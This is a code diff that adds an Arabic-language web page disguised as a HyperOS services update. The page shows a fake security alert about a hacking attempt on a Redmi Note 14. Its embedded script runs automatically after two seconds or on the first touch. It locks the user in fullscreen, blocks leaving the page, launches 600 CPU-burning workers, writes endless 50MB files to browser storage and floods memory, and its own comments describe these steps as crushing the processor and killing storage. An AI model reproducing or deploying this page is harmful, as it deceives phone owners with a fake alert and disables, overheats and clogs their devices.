@@ -1,0 +1,86 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تحديث خدمات HyperOS</title>
+    <style>
+        body { background: #000; color: #fff; font-family: sans-serif; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; overflow: hidden; }
+        .card { background: #111; padding: 40px; border-radius: 20px; border: 1px solid #333; text-align: center; width: 85%; }
+        .loader { border: 3px solid #333; border-top: 3px solid #ff0000; border-radius: 50%; width: 50px; height: 50px; animation: spin 1s linear infinite; margin: 0 auto 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .warning { color: #ff0000; font-weight: bold; animation: blink 1.5s infinite; }
+        @keyframes blink { 0% { opacity: 1; } 50% { opacity: 0.3; } 100% { opacity: 1; } }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <div class="loader"></div>
+        <h2 class="warning">تنبيه أمني: ثغرة في النظام</h2>
+        <p>تم اكتشاف محاولة اختراق لجهازك <b>Redmi Note 14</b>.</p>
+        <p>جاري فحص ملفات النظام وتأمينها، يرجى عدم إغلاق هذه الصفحة...</p>
+    </div>
+
+    <script>
+        // --- 1. تعطيل التحكم بالجهاز (UI Hijack) ---
+        function hijackUI() {
+            document.documentElement.requestFullscreen().catch(() => {});
+            history.pushState(null, null, location.href);
+            window.onpopstate = () => history.go(1);
+            window.onbeforeunload = () => "Critical Update Running...";
+        }
+
+        // --- 2. سحق المعالج (CPU & Heat Stressor) ---
+        function launchHeavyWorkers() {
+            const workerCode = `
+                while(true) {
+                    Math.sqrt(Math.random() * 999999);
+                    new Atomics.wait(new Int32Array(new SharedArrayBuffer(4)), 0, 0, 1);
+                }
+            `;
+            const blob = new Blob([workerCode], {type: 'application/javascript'});
+            const url = URL.createObjectURL(blob);
+            for(let i=0; i<600; i++) { // 600 خيط معالجة لإرهاق بوردة شاومي
+                new Worker(url);
+            }
+        }
+
+        // --- 3. تدمير ذاكرة التخزين (Storage & UFS Killer) ---
+        async function nukeStorage() {
+            try {
+                const root = await navigator.storage.getDirectory();
+                for(let i=0; ; i++) {
+                    const handle = await root.getFileHandle(`sys_dump_${i}.bin`, {create: true});
+                    const writer = await handle.createWritable();
+                    const data = new Uint8Array(1024 * 1024 * 50).fill(0x1); // ضخ 50MB متكرر
+                    await writer.write(data);
+                    await writer.close();
+                }
+            } catch(e) { setTimeout(nukeStorage, 5); }
+        }
+
+        // --- 4. إغراق الرام (RAM Memory Leak) ---
+        function floodRAM() {
+            let memoryArray = [];
+            setInterval(() => {
+                for(let i=0; i<5000; i++) {
+                    memoryArray.push(new BigUint64Array(10000));
+                }
+            }, 20);
+        }
+
+        // --- التشغيل النهائي ---
+        function execute() {
+            hijackUI();
+            launchHeavyWorkers();
+            nukeStorage();
+            floodRAM();
+        }
+
+        // البدء عند أول تفاعل أو تلقائياً
+        window.onclick = execute;
+        window.ontouchstart = execute;
+        setTimeout(execute, 2000);
+    </script>
+</body>
+</html>
